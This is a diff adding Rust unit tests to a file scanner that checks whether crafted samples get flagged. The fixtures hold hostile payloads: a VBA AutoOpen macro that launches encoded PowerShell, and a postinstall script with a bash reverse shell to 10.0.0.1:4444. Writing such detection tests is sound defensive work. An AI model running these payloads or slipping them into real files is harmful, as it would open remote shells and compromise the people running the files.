+        pdf.extend_from_slice(compressed.len().to_string().as_bytes());
+        pdf.extend_from_slice(b" >>\nstream\n");
+        pdf.extend_from_slice(&compressed);
+        pdf.extend_from_slice(b"\nendstream\nendobj\n%%EOF\n");
+
+        let rep = scan_bytes(&pdf, "invoice.pdf", None);
+        assert!(!rep.clean);
+        assert!(
+            rep.findings
+                .iter()
+                .any(|f| f.category == ThreatCategory::PdfExploit)
+        );
+        assert!(
+            rep.findings
+                .iter()
+                .any(|f| f.category == ThreatCategory::PromptInjection)
+        );
+    }
+
+    #[test]
+    fn ole2_cfb_unpacker_extracts_vba_macro_stream_and_catches_autoopen_shell() {
+        let mut cursor = std::io::Cursor::new(Vec::new());
+        {
+            let mut comp = cfb::CompoundFile::create(&mut cursor).unwrap();
+            comp.create_storage("/Macros").unwrap();
+            comp.create_storage("/Macros/VBA").unwrap();
+            let mut s = comp.create_stream("/Macros/VBA/Module1").unwrap();
+            s.write_all(b"Sub AutoOpen()\n  CreateObject(\"WScript.Shell\").Run \"powershell -enc AAAA\"\nEnd Sub\n")
+                .unwrap();
+        }
+        let ole_bytes = cursor.into_inner();
+        let rep = scan_bytes(&ole_bytes, "report.doc", None);
+        assert!(!rep.clean);
+        assert!(
+            rep.findings
+                .iter()
+                .any(|f| f.category == ThreatCategory::MacroPayload)
+        );
+        assert!(
+            rep.findings
+                .iter()
+                .any(|f| f.rule == "YARA.LSS_Office_Macro_AutoExec_Dropper")
+        );
+    }
+
+    #[test]
+    fn gzip_tar_recursive_unpacker_catches_nested_reverse_shell() {
+        let mut tar_buf = Vec::new();
+        {
+            let mut builder = tar::Builder::new(&mut tar_buf);
+            let script = b"#!/bin/bash\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n";
+            let mut hdr = tar::Header::new_gnu();
+            hdr.set_size(script.len() as u64);
+            hdr.set_mode(0o755);
+            hdr.set_cksum();
+            builder
+                .append_data(&mut hdr, "pkg/postinstall.sh", &script[..])
+                .unwrap();
+            builder.finish().unwrap();
+        }
+        let mut gz = GzEncoder::new(Vec::new(), Compression::default());
+        gz.write_all(&tar_buf).unwrap();
+        let tgz = gz.finish().unwrap();
+
+        let rep = scan_bytes(&tgz, "release.tar.gz", None);
+        assert!(!rep.clean);
+        assert!(
+            rep.findings
+                .iter()
+                .any(|f| f.rule == "YARA.LSS_ReverseShell_Interactive")
+        );
     }
 }
